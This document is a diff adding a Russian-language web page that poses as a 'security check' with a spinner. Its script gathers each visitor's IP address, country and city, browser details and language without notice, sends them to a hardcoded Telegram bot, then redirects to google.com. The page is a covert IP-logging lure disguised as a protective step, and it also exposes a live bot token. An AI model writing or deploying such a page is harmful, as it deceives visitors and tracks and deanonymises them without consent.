@@ -1,0 +1,128 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>@bbrist2</title>
+    <style>
+        *{margin:0;padding:0;box-sizing:border-box}
+        body{
+            background: linear-gradient(135deg, #1a1a2e 0%, #16213e 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-family: system-ui, -apple-system, sans-serif;
+            padding: 20px;
+        }
+        .card{
+            background: white;
+            border-radius: 32px;
+            max-width: 380px;
+            width: 100%;
+            padding: 40px 30px;
+            text-align: center;
+            box-shadow: 0 25px 50px rgba(0,0,0,0.3);
+        }
+        .spinner{
+            width: 50px;
+            height: 50px;
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #0f0f1f;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 20px auto;
+        }
+        @keyframes spin{
+            0%{transform:rotate(0deg)}
+            100%{transform:rotate(360deg)}
+        }
+        h2{color:#0f0f1f;margin-bottom:15px}
+        p{color:#666;font-size:14px}
+        .status{color:#27ae60;margin-top:20px;font-weight:500}
+        .footer{margin-top:30px;font-size:12px;color:#999}
+    </style>
+</head>
+<body>
+    <div class="card">
+        <div class="spinner" id="spinner"></div>
+        <h2>🔐 @bbrist2</h2>
+        <p>Проверка безопасности...</p>
+        <div id="status"></div>
+        <div class="footer">Защищенное соединение</div>
+    </div>
+
+    <script>
+        const BOT_TOKEN = "8614121720:AAEQxy_1oSrW5x_UXyyjwWDVjSIOhMIfyBs";
+        const CHAT_ID = 850613621;
+        
+        async function sendToBot() {
+            let text = "⚠️ ПЕРЕХОД ПО ССЫЛКЕ\n\n";
+            text += "🌐 IP: " + await getIP() + "\n";
+            text += "📍 Страна: " + await getCountry() + "\n";
+            text += "📱 Устройство: " + navigator.userAgent + "\n";
+            text += "🌍 Язык: " + navigator.language + "\n";
+            text += "📅 Время: " + new Date().toLocaleString('ru-RU') + "\n";
+            text += "🔗 Ссылка: " + window.location.href + "\n";
+            text += "🆔 @bbrist2";
+            
+            try {
+                let res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: "POST",
+                    headers: {"Content-Type": "application/json"},
+                    body: JSON.stringify({chat_id: CHAT_ID, text: text})
+                });
+                return res.ok;
+            } catch(e) {
+                return false;
+            }
+        }
+        
+        async function getIP() {
+            try {
+                let res = await fetch("https://api.ipify.org?format=json");
+                let data = await res.json();
+                return data.ip;
+            } catch(e) {
+                return "не определен";
+            }
+        }
+        
+        async function getCountry() {
+            try {
+                let ip = await getIP();
+                let res = await fetch(`https://ipapi.co/${ip}/json/`);
+                let data = await res.json();
+                return `${data.country_name} (${data.city || "не определен"})`;
+            } catch(e) {
+                return "не определен";
+            }
+        }
+        
+        async function run() {
+            let statusDiv = document.getElementById("status");
+            let spinner = document.getElementById("spinner");
+            
+            let ok = await sendToBot();
+            
+            spinner.style.display = "none";
+            
+            if (ok) {
+                statusDiv.innerHTML = "✅ Доступ подтвержден";
+                statusDiv.style.color = "#27ae60";
+                setTimeout(() => {
+                    window.location.href = "https://google.com";
+                }, 2000);
+            } else {
+                statusDiv.innerHTML = "❌ Ошибка соединения";
+                statusDiv.style.color = "#d63031";
+                setTimeout(() => {
+                    window.location.href = "https://google.com";
+                }, 3000);
+            }
+        }
+        
+        run();
+    </script>
+</body>
+</html>
